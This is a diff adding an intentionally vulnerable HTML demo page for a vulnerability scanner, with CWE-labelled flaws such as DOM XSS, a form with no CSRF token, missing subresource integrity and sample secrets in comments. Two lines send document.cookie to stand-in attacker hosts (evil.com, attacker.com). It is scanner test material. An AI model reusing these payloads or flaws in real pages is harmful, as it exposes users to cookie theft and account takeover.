@@ -1,0 +1,79 @@
+<!DOCTYPE html>
+<!--
+  example_vulnerable.html
+  CVEHunterAI Demo File — Intentionally Vulnerable HTML
+  This file is for demonstration/testing purposes ONLY.
+  Run: python analyzer.py example_vulnerable.html --lang html
+-->
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Vulnerable Demo Page</title>
+    <!-- CWE-693: Missing Content-Security-Policy header/meta tag -->
+    <!-- CWE-829: External script without SRI (Subresource Integrity) -->
+    <script src="https://cdn.jsdelivr.net/npm/jquery@3.6.0/dist/jquery.min.js"></script>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/bootstrap/5.1.3/js/bootstrap.min.js"></script>
+    <link rel="stylesheet" href="http://cdnjs.cloudflare.com/ajax/libs/bootstrap/5.1.3/css/bootstrap.min.css">
+    <!-- CWE-311: Mixed content — HTTP resource on HTTPS page -->
+</head>
+<body>
+
+    <!-- CWE-352: POST form without a CSRF token -->
+    <form method="post" action="/transfer">
+        <label>Amount: <input type="text" name="amount"></label>
+        <label>To Account: <input type="text" name="to_account"></label>
+        <button type="submit">Transfer</button>
+        <!-- Missing: <input type="hidden" name="csrf_token" value="..."> -->
+    </form>
+
+    <!-- CWE-522: Password field without autocomplete="off" -->
+    <form method="post" action="/login">
+        <input type="text" name="username" placeholder="Username">
+        <input type="password" name="password" placeholder="Password">
+        <!-- VULNERABLE: no autocomplete="off" on password field -->
+        <button type="submit">Login</button>
+    </form>
+
+    <!-- CWE-79: javascript: URI in anchor tag -->
+    <a href="javascript:alert(document.cookie)">Click me</a>
+    <a href="javascript:void(document.location='https://evil.com/?c='+document.cookie)">Free Gift</a>
+
+    <!-- CWE-1022: target="_blank" without noopener (reverse tabnapping) -->
+    <a href="https://external-site.com" target="_blank">Visit our partner</a>
+    <a href="https://social-media.com/share" target="_blank" rel="">Share</a>
+
+    <!-- CWE-79: Inline event handlers (bypass CSP unsafe-inline) -->
+    <button onclick="processInput(this.value)">Process</button>
+    <img src="logo.png" onerror="fetch('https://attacker.com/steal?c='+document.cookie)">
+    <input type="text" onfocus="logInput(this.value)" onblur="sendData(this.value)">
+
+    <!-- CWE-615: Sensitive information in HTML comments -->
+    <!-- TODO: fix SQL injection in /api/users endpoint -->
+    <!-- Database password: Admin@12345 (temporary) -->
+    <!-- API integration key: 8f2a1b3c4d5e6f7a8b9c0d1e2f3a4b5c -->
+
+    <!-- CWE-601: meta refresh redirect to external URL -->
+    <meta http-equiv="refresh" content="5; url=https://external-redirect.com/landing">
+
+    <!-- CWE-1021: Framing another site (iframe without sandbox) -->
+    <iframe src="https://trusted-partner.com/widget" width="400" height="300"></iframe>
+
+    <!-- CWE-20: Input without validation attributes -->
+    <form method="get" action="/search">
+        <input type="text" name="query" placeholder="Search...">
+        <!-- No pattern, minlength, or maxlength -->
+        <button type="submit">Search</button>
+    </form>
+
+    <script>
+        // CWE-79: DOM XSS — reading URL param and writing to DOM
+        const params = new URLSearchParams(window.location.search);
+        document.getElementById('output').innerHTML = params.get('msg');  // XSS
+
+        // CWE-312: Sensitive data in localStorage  
+        localStorage.setItem('token', 'eyJhbGciOiJIUzI1NiJ9.eyJ1c2VyIjoiYWRtaW4ifQ.xxx');
+    </script>
+
+    <div id="output"></div>
+</body>
+</html>
